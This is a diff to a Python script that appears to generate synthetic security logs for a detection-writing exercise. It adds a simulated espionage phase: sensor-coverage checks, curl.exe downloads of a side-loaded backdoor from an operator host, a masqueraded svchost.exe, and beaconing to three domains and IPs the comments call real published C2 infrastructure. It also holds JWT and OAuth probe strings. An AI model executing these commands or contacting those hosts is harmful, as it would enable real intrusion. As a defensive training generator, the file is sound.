@@ -10,7 +10,8 @@ web shell and WinRM/PsExec pivoting.
 This pack replays that behaviour against a fictitious customer portal so
 attendees can hunt it and write detections:
   SRV-WEB-01  IIS + PHP (FastCGI) + MySQL, portal.contoso-lab.example
-  SRV-SQL-01  existing database server, reached later over WinRM
+  SRV-SQL-01  existing database server, reached later over WinRM, where the
+              operator deploys BLOODALCHEMY (VAPOR PANDA's backdoor, real C2)
 
                       ---- WHAT THIS FILE IS ----
 It is a SYNTHETIC LOG GENERATOR, exactly like generate_sidecopy.py. It emits
@@ -75,6 +76,21 @@ JWT_NONE = "eyJhbGciOiJub25lIn0.eyJzdWIiOiJhZG1pbiJ9."   # published alg:none pr
 OAUTH_BAD = "code=AAAA&state=notvalidb64!!"              # published OAuth probe
 WEBHOOK = "webhook.site"
 WEBHOOK_IP = "192.0.2.77"             # lab address standing in for the service
+
+# BLOODALCHEMY - VAPOR PANDA's follow-through after ARTEX access (CrowdStrike, 29 Oct 2026,
+# "VAPOR PANDA Uses AI-Driven ARTEX to Scale a Global Espionage Campaign").
+# PUBLISHED: the three C2 domains with their IPs, the three SHA-256s and the side-loading
+# chain (GameHook binary renamed svchost.exe -> graphics-hook-filter64.dll -> decrypts
+# graphics-hook_config.bin), and the sensor-coverage check (tasklist + folder listings).
+# LAB ASSUMPTIONS (not in the report): download host/URLs, drop folder, file sizes,
+# port 443 and the beacon rhythm.
+BA_C2 = [("nginxmysql.com", "45.153.126.223"), ("sqlserver-sqlite.com", "89.46.234.50"),
+         ("www.ddduuuppp.com", "192.121.47.20")]
+BA_FILES = [("svchost.exe", "49fe70419fd19b81ca8d730a6ef7c1ec71b681d60b390761070d42686c7d2068", 187904),
+            ("graphics-hook-filter64.dll", "3fb5a9fb3e2cb1d6208966bd4e55d10282d19c7250d827efa560463d60a12ee4", 146432),
+            ("graphics-hook_config.bin", "364251838edfcf5ef1107fa692da3c5bd9a540482449f645992830134bf807ab", 391168)]
+BA_DIR = r"C:\ProgramData\Microsoft\DeviceSync"       # lab assumption
+BA_DL_HOST = OPS_HOST                                  # lab assumption: the operator's open directory
 
 UA_NORMA = "norma/0.4"                                   # page-reading lib UA
 UA_SPA = "Mozilla/5.0 (spa-api-recon)"
@@ -166,6 +182,18 @@ def myq(t, query, status=0, cls="select", truth="noise", user="portal_app", wrot
          "message": query[:300]}
     if wrote:
         e["mysql"]["audit"]["wrote_file"] = wrote
+    emit(t, e, truth)
+
+
+def ev_load(t, p, dll, sha256, signed, truth="noise"):
+    """Sysmon event 7 (image loaded)."""
+    name = dll.rsplit("\\", 1)[-1]
+    e = win(p["h"], "sysmon", 7, ["library"], ["start"], "Image loaded", f"Image loaded: {dll}", p["user"])
+    e["process"] = pf(p, full=False)
+    e["dll"] = {"path": dll, "name": name, "hash": {"sha256": sha256},
+                "code_signature": {"exists": signed, "trusted": signed}}
+    e["winlog"]["event_data"] = {"Image": p["executable"], "ImageLoaded": dll, "ProcessGuid": p["entity_id"],
+                                 "Hashes": "SHA256=" + sha256.upper(), "Signed": "true" if signed else "false"}
     emit(t, e, truth)
 
 
@@ -456,6 +484,43 @@ def build_attack(php_of):
     wsm = proc(SQL, WSMPROV, f'"{WSMPROV}" -Embedding', user="svc-iis")
     ev_start(at(150, 22), wsm, A)
     ev_start(at(150, 26), proc(SQL, "whoami", "whoami /all", parent=wsm, user="svc-iis"), A)
+
+    # --- Phase 8b (B+156): VAPOR PANDA follow-through - BLOODALCHEMY on SRV-SQL-01 -------
+    # 1. sensor-coverage check: which EDR/telemetry agents are installed here?
+    t = at(156)
+    for cmd in ("tasklist /v", 'cmd.exe /c dir "C:\\Program Files\\CrowdStrike"',
+                'cmd.exe /c dir "C:\\Program Files\\Elastic\\Agent"', 'cmd.exe /c dir "C:\\Windows\\Sysmon64.exe"'):
+        exe = "tasklist" if cmd.startswith("tasklist") else EXE["cmd"]
+        ev_start(t, proc(SQL, exe, cmd, parent=wsm, user="svc-iis"), A)
+        t += timedelta(seconds=rnd.randint(3, 14))
+    # 2. fetch the three BLOODALCHEMY files from the operator's open directory
+    t = at(158)
+    ev_start(t, proc(SQL, EXE["cmd"], f'cmd.exe /c mkdir "{BA_DIR}"', parent=wsm, user="svc-iis"), A)
+    for name, digest, size in BA_FILES:
+        t += timedelta(seconds=rnd.randint(4, 12))
+        url = f"http://{BA_DL_HOST}/{name}"
+        cu = proc(SQL, CURL, f'curl.exe -s -o "{BA_DIR}\\{name}" {url}', parent=wsm, user="svc-iis")
+        ev_start(t, cu, A)
+        ev_net(jit(t, 0.3), cu, BA_DL_HOST, 80, None, A)
+        ev_proxy(jit(t, 0.6), SQL, "GET", url, 200, 190, size, "curl/8.9.1", BA_DL_HOST, A)
+        ev_file(jit(t + timedelta(seconds=1)), cu, rf"{BA_DIR}\{name}", size, A)
+        EVENTS[-1]["file"]["hash"] = {"sha256": digest}
+    # 3. run the renamed GameHook binary; it side-loads the malicious DLL
+    masq_path = rf"{BA_DIR}\svchost.exe"
+    masq = proc(SQL, masq_path, f'"{masq_path}"', parent=wsm, user="svc-iis", sha256=BA_FILES[0][1])
+    ev_start(at(160), masq, A)
+    ev_load(at(160, 1), masq, rf"{BA_DIR}\graphics-hook-filter64.dll", BA_FILES[1][1], False, A)
+    # 4. HTTPS C2 to the published BLOODALCHEMY infrastructure, until containment
+    t, n = at(161), 0
+    while t < T0 + timedelta(hours=5):
+        dom, ip = BA_C2[n % 3]
+        if n % 4 == 0:
+            ev_dns(t, masq, dom, ip, A)
+        ev_net(jit(t, 0.2), masq, ip, 443, dom, A)
+        ev_proxy(jit(t, 0.5), SQL, "CONNECT", f"https://{dom}/", 200, rnd.randint(900, 1700),
+                 rnd.randint(400, 4200), "-", ip, A)
+        t += timedelta(seconds=rnd.randint(240, 420))
+        n += 1
 
     # --- Phase 9 (B+160..): low-and-slow record harvesting through the API -----------
     t = at(160)
